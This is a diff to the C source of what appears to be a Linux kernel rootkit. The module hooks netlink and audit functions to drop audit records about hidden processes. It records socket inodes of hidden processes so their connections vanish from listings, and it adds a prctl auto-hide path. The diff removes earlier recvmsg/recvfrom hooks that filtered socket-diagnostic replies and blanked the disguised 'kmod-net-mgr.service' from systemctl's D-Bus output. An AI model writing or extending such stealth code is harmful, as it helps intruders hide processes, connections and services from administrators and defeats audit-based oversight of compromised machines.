@@ -12,8 +12,6 @@
 #include "../include/hiding_tcp.h"
 
 static int (*orig_netlink_unicast)(struct sock *ssk, struct sk_buff *skb, u32 portid, int nonblock);
-static asmlinkage long (*orig_recvmsg)(const struct pt_regs *regs);
-static asmlinkage long (*orig_recvfrom)(const struct pt_regs *regs);
 static struct audit_buffer *(*orig_audit_log_start)(struct audit_context *ctx, gfp_t gfp_mask, int type);
 
 static atomic_t blocked_audits = ATOMIC_INIT(0);
@@ -47,6 +45,18 @@ notrace void add_hidden_socket_inode(unsigned long ino)
     
     spin_unlock_irqrestore(&hidden_inode_lock, flags);
 }
+
+notrace int hidden_socket_inode_count(void)
+{
+    unsigned long flags;
+    int n;
+
+    spin_lock_irqsave(&hidden_inode_lock, flags);
+    n = hidden_inode_count;
+    spin_unlock_irqrestore(&hidden_inode_lock, flags);
+    return n;
+}
+EXPORT_SYMBOL(hidden_socket_inode_count);
 
 notrace bool is_inode_hidden(unsigned long ino)
 {
@@ -93,6 +103,7 @@ notrace static void scan_task_sockets(struct task_struct *task)
     unsigned int fd;
     struct file *file;
     struct inode *inode;
+    int socks = 0;
 
     task_lock(task);
     files = task->files;
@@ -110,8 +121,10 @@ notrace static void scan_task_sockets(struct task_struct *task)
                 continue;
 
             inode = file_inode(file);
-            if (inode && S_ISSOCK(inode->i_mode))
+            if (inode && S_ISSOCK(inode->i_mode)) {
+                socks++;
                 add_hidden_socket_inode(inode->i_ino);
+            }
         }
     }
     spin_unlock(&files->file_lock);
@@ -145,10 +158,22 @@ notrace static void scan_hidden_process_sockets(void)
 {
     int hidden[AUDIT_SCAN_HIDDEN_MAX];
     int children[AUDIT_SCAN_CHILD_MAX];
+    int nh, nc;
 
-    scan_pid_list(hidden, hidden_pids_snapshot(hidden, AUDIT_SCAN_HIDDEN_MAX));
-    scan_pid_list(children, child_pids_snapshot(children, AUDIT_SCAN_CHILD_MAX));
+    nh = hidden_pids_snapshot(hidden, AUDIT_SCAN_HIDDEN_MAX);
+    nc = child_pids_snapshot(children, AUDIT_SCAN_CHILD_MAX);
+    scan_pid_list(hidden, nh);
+    scan_pid_list(children, nc);
 }
+
+/* Exported wrapper for the prctl auto-hide path (hidden_pids.c): a
+ * freshly hidden process's socket inodes must be registered before the
+ * next audit message happens to arrive. */
+notrace void nch_scan_hidden_process_sockets(void)
+{
+    scan_hidden_process_sockets();
+}
+EXPORT_SYMBOL(nch_scan_hidden_process_sockets);
 
 static notrace const char* find_substring_safe(const char *haystack, size_t haystack_len, 
                                                const char *needle, size_t needle_len)
@@ -178,7 +203,24 @@ static notrace pid_t extract_pid_from_audit_msg(const char *data, size_t len)
         return -1;
     
     data_end = data + len;
-    pid_start = find_substring_safe(data, len, "pid=", 4);
+    /* "ppid=" contains "pid="; only accept a standalone pid= token. */
+    pid_start = NULL;
+    {
+        const char *scan = data;
+        size_t remaining = len;
+        while (remaining >= 4) {
+            const char *hit = find_substring_safe(scan, remaining, "pid=", 4);
+            if (!hit)
+                break;
+            if (hit == data || hit[-1] == ' ' || hit[-1] == '\t' ||
+                hit[-1] == ':' || hit[-1] == '(' || hit[-1] == ',') {
+                pid_start = hit;
+                break;
+            }
+            scan = hit + 4;
+            remaining = (size_t)(data_end - scan);
+        }
+    }
     if (!pid_start)
         return -1;
     
@@ -490,228 +532,6 @@ static notrace int hook_netlink_unicast(struct sock *ssk, struct sk_buff *skb,
 
 send_normal:
     return orig_netlink_unicast(ssk, skb, portid, nonblock);
-}
-
-/* Gather a recvmsg reply spanning several iovecs into one kernel buffer.
- * cap at 1024 iovecs matches the upstream netlink fix; fail open if the
- * user vector can't be copied completely. */
-static notrace bool nch_iov_gather(struct user_msghdr *kmsg, struct iovec *iov,
-                                   void *buf, size_t len)
-{
-    size_t off = 0, remaining = len, iovcnt;
-
-    if (!kmsg->msg_iov || kmsg->msg_iovlen < 1 || kmsg->msg_iovlen > 1024)
-        return false;
-
-    for (iovcnt = 0; iovcnt < kmsg->msg_iovlen && remaining; iovcnt++) {
-        if (copy_from_user(iov, &kmsg->msg_iov[iovcnt], sizeof(*iov)))
-            return false;
-        if (!iov->iov_base || iov->iov_len == 0)
-            continue;
-        if (iov->iov_len > remaining)
-            iov->iov_len = remaining;
-        if (copy_from_user((char *)buf + off, iov->iov_base, iov->iov_len))
-            return false;
-        off += iov->iov_len;
-        remaining -= iov->iov_len;
-    }
-    return remaining == 0;
-}
-
-static notrace bool nch_iov_scatter(struct user_msghdr *kmsg, struct iovec *iov,
-                                    const void *buf, size_t len)
-{
-    size_t off = 0, remaining = len, iovcnt;
-
-    if (!kmsg->msg_iov || kmsg->msg_iovlen < 1 || kmsg->msg_iovlen > 1024)
-        return false;
-
-    for (iovcnt = 0; iovcnt < kmsg->msg_iovlen && remaining; iovcnt++) {
-        if (copy_from_user(iov, &kmsg->msg_iov[iovcnt], sizeof(*iov)))
-            return false;
-        if (!iov->iov_base || iov->iov_len == 0)
-            continue;
-        if (iov->iov_len > remaining)
-            iov->iov_len = remaining;
-        if (copy_to_user(iov->iov_base, (const char *)buf + off, iov->iov_len))
-            return false;
-        off += iov->iov_len;
-        remaining -= iov->iov_len;
-    }
-    return remaining == 0;
-}
-
-static notrace noinline asmlinkage long hook_recvmsg(const struct pt_regs *regs)
-{
-    long ret;
-    int fd, err;
-    struct user_msghdr __user *umsg;
-    struct user_msghdr *kmsg = NULL;
-    struct iovec *iov = NULL;
-    struct socket *sock;
-    int protocol;
-    unsigned char *kbuf = NULL;
-    long new_len;
-    bool is_dbus = false;
-
-    ret = orig_recvmsg(regs);
-
-    if (ret <= 0)
-        return ret;
-
-    /* On 5.1+, __x64_sys_recvmsg(pt_regs*): regs->di = ptr to syscall pt_regs.
-     * Double-dereference to get actual fd and umsg. */
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,1,0)
-    {
-        const struct pt_regs *_sr = (const struct pt_regs *)regs->di;
-        fd = _sr ? (int)_sr->di : (int)regs->di;
-        umsg = _sr ? (struct user_msghdr __user *)_sr->si :
-                     (struct user_msghdr __user *)regs->si;
-    }
-#else
-    fd = (int)regs->di;
-    umsg = (struct user_msghdr __user *)regs->si;
-#endif
-
-    err = 0;
-    sock = sockfd_lookup(fd, &err);
-    if (!sock)
-        return ret;
-
-    /* F15: Check AF_UNIX D-Bus before the AF_NETLINK early-exit.
-     * systemctl list-units communicates via D-Bus on AF_UNIX sockets.
-     * We filter those messages for systemctl only. */
-    if (sock->sk->sk_family == AF_UNIX) {
-        char comm[TASK_COMM_LEN];
-        get_task_comm(comm, current);
-        is_dbus = (strncmp(comm, "systemctl", 9) == 0);
-    }
-
-    if (!is_dbus && sock->sk->sk_family != AF_NETLINK) {
-        sockfd_put(sock);
-        return ret;
-    }
-
-    protocol = is_dbus ? 0 : sock->sk->sk_protocol;
-    sockfd_put(sock);
-
-    if (!is_dbus && protocol != NETLINK_SOCK_DIAG && protocol != NETLINK_NETFILTER)
-        return ret;
-
-    /* HARDENED_USERCOPY (Ubuntu 5.4/5.15): stack buffers passed to
-     * copy_to_user/copy_from_user in ftrace-hooked functions fail
-     * the frame-based object-size check. Use kmalloc'd memory. */
-    kmsg = kmalloc(sizeof(*kmsg), GFP_KERNEL);
-    if (!kmsg)
-        return ret;
-
-    if (copy_from_user(kmsg, umsg, sizeof(*kmsg)) != 0)
-        goto out;
-
-    if (kmsg->msg_iovlen < 1 || !kmsg->msg_iov)
-        goto out;
-
-    iov = kmalloc(sizeof(*iov), GFP_KERNEL);
-    if (!iov)
-        goto out;
-
-    kbuf = kvmalloc(ret, GFP_KERNEL);
-    if (!kbuf)
-        goto out;
-
-    if (!nch_iov_gather(kmsg, iov, kbuf, (size_t)ret))
-        goto out;
-
-    if (is_dbus) {
-        /* F15: D-Bus message filter — blank "kmod-net-mgr.service". */
-        if (nch_filter_dbus_msg(kbuf, ret))
-            (void)nch_iov_scatter(kmsg, iov, kbuf, (size_t)ret);
-    } else {
-        new_len = tcp_hiding_filter_netlink(protocol, kbuf, ret);
-        if (new_len > 0 && new_len < ret) {
-            if (nch_iov_scatter(kmsg, iov, kbuf, (size_t)new_len))
-                ret = new_len;
-        }
-    }
-
-out:
-    kvfree(kbuf);
-    kfree(iov);
-    kfree(kmsg);
-    return ret;
-}
-
-static notrace asmlinkage long hook_recvfrom(const struct pt_regs *regs)
-{
-    long ret;
-    int fd, err;
-    void __user *ubuf;
-    struct socket *sock;
-    int protocol;
-    unsigned char *kbuf = NULL;
-    long new_len;
-    bool is_dbus = false;
-
-    ret = orig_recvfrom(regs);
-    
-    if (ret <= 0)
-        return ret;
-
-    /* Double-deref for 5.1+ syscall wrapper */
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,1,0)
-    { const struct pt_regs *_sr2 = (const struct pt_regs *)regs->di;
-      fd = _sr2 ? (int)_sr2->di : (int)regs->di; }
-#else
-    fd = (int)regs->di;
-#endif
-    ubuf = (void __user *)regs->si;
-
-    err = 0;
-    sock = sockfd_lookup(fd, &err);
-    if (!sock)
-        return ret;
-    
-    /* F15: Check AF_UNIX D-Bus before the AF_NETLINK early-exit. */
-    if (sock->sk->sk_family == AF_UNIX) {
-        char comm[TASK_COMM_LEN];
-        get_task_comm(comm, current);
-        is_dbus = (strncmp(comm, "systemctl", 9) == 0);
-    }
-
-    if (!is_dbus && sock->sk->sk_family != AF_NETLINK) {
-        sockfd_put(sock);
-        return ret;
-    }
-
-    protocol = is_dbus ? 0 : sock->sk->sk_protocol;
-    sockfd_put(sock);
-
-    if (!is_dbus && protocol != NETLINK_SOCK_DIAG && protocol != NETLINK_NETFILTER)
-        return ret;
-
-    kbuf = kvmalloc(ret, GFP_KERNEL);
-    if (!kbuf)
-        return ret;
-
-    if (copy_from_user(kbuf, ubuf, ret)) {
-        kvfree(kbuf);
-        return ret;
-    }
-
-    if (is_dbus) {
-        /* F15: D-Bus message filter — blank "kmod-net-mgr.service". */
-        if (nch_filter_dbus_msg(kbuf, ret))
-            (void)copy_to_user(ubuf, kbuf, ret);
-    } else {
-        new_len = tcp_hiding_filter_netlink(protocol, kbuf, ret);
-        if (new_len != ret && new_len > 0) {
-            if (copy_to_user(ubuf, kbuf, new_len) == 0)
-                ret = new_len;
-        }
-    }
-
-    kvfree(kbuf);
-    return ret;
 }
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
